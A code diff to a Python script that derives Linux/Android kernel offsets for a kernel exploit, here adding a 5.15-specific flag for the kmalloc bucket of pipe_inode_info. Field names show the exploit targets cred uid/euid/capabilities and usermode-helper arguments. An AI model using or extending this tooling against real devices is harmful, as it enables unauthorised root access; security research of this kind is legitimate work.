@@ -53,6 +53,7 @@ ARM64_IMAGE_MAGIC = b"ARM\x64"
 # offsets.h so one header replaces the whole #define block in the exploit.
 STATIC_DEFINES = {
     "WR_PIPE_FAKE_OFF": (0x28, "U"),
+    "WR_PIPE_ALLOC_100": (0, ""),
     "CALIB_MIN_COUNT": (200, "ULL"),
     "ASHMEM_NAME_LEN_": (256, ""),
     "ASHMEM_PREFIX_LEN": (11, ""),
@@ -969,6 +970,11 @@ def derive(elf: Elf, symbols: dict[str, tuple[int, str]], funcs: list[tuple[int,
     cred_req = btf_size("pipe_inode_info")
     add("CRED_REQ", cred_req, "sizeof(struct pipe_inode_info) (kmalloc request)")
     add("CRED_ALLOC", kmalloc_bucket(cred_req), "kmalloc bucket for CRED_REQ")
+    # 5.15 kernels report the pipe_inode_info request 0xb8 in the 0x100 bucket.
+    match = re.search(r"(?:Linux version\s+)?(\d+)\.(\d+)", kernel_version or "")
+    is_515 = bool(match) and (int(match.group(1)), int(match.group(2))) == (5, 15)
+    add("WR_PIPE_ALLOC_100", 1 if is_515 else 0,
+        "accept the 0x100 bucket for pipe_inode_info on 5.15", "")
     add("CRED_UID_OFF", btf_off("cred", "uid"), "offsetof(struct cred, uid)")
     add("CRED_EUID_OFF", btf_off("cred", "euid"), "offsetof(struct cred, euid)")
     add("CRED_CAPEFF_OFF", btf_off("cred", "cap_effective"), "offsetof(struct cred, cap_effective)")
@@ -1119,7 +1125,7 @@ def write_offsets_header(path: Path, build: str, kernel_version: str,
         "STATIC_TIMER_SITE", "TIMER_SITE_LOW16", "TIMER_ALLOC", "KITIMER_IT_OFF",
         "LINEAR_MAP_BASE", "VMEMMAP_BASE", "MEMSTART_PAGE", "STRUCT_PAGE_SIZE",
         "ANON_PIPE_BUF_OPS_STATIC", "WR_PIPE_FAKE_OFF",
-        "WR_PIPE_BUFS", "WR_PIPE_HEAD", "WR_PIPE_TAIL",
+        "WR_PIPE_BUFS", "WR_PIPE_HEAD", "WR_PIPE_TAIL", "WR_PIPE_ALLOC_100",
         "WR_SI_COMPLETE", "WR_SI_PATH", "WR_SI_ARGV", "WR_SI_ENVP",
         "WR_SI_WAIT", "WR_SI_RETVAL",
         "WR_WQ_DFL_PWQ", "WR_WQ_NUMA_PWQ0",
